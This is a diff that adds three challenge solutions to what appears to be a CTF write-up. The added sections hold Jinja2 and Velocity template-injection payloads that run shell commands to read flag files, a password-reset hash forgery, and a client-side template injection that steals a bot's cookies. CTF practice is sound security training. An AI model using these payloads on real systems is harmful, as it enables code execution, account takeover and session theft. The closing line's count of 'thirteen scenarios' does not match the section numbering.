@@ -188,6 +188,39 @@ r = requests.post("<base>/server_status",
 print(r.text)
 ```
 
+## 14. Guild
+
+```python
+# Bio (passes the substring filter)
+{{ User.query.filter_by(username="admin").first().email }}
+# reset hash = sha256(admin_email)
+# POST /changepasswd/<hash> with new password
+# Upload JPEG with EXIF Artist:
+# {{ ''.__class__.__base__.__subclasses__()[527]('cat /app/flag.txt', shell=True, stdout=-1).communicate() }}
+# POST /verify as admin, then read the rendered "Verified!" response
+```
+
+## 15. Labyrinth Linguist
+
+```python
+payload = ("#set($x='')"
+           "#set($p=$x.class.forName('java.lang.Runtime').getRuntime().exec('cat /flag.txt'))"
+           "#set($b=$p.getInputStream().readAllBytes())"
+           "#set($enc=$x.class.forName('java.util.Base64').getEncoder())"
+           "$enc.encodeToString($b)")
+requests.post(base, data={'text': payload})
+```
+
+## 16. Uplinks
+
+```python
+payload = "{{ [].constructor.constructor(\"fetch('/agent/tickets/%d/reply',"
+           "{method:'POST',headers:{'Content-Type':'application/json'},"
+           "body:JSON.stringify({message:document.cookie})})\")() }}" % ticket_id
+requests.post(f'{base}/api/tickets/{ticket_id}/messages', json={'message': payload})
+# wait for the agent bot, then GET /tickets/<id> and read the agent reply
+```
+
 ## Verification
 
 All thirteen scenarios were solved against the assigned arena instances and the flags were accepted by the CTF platform.
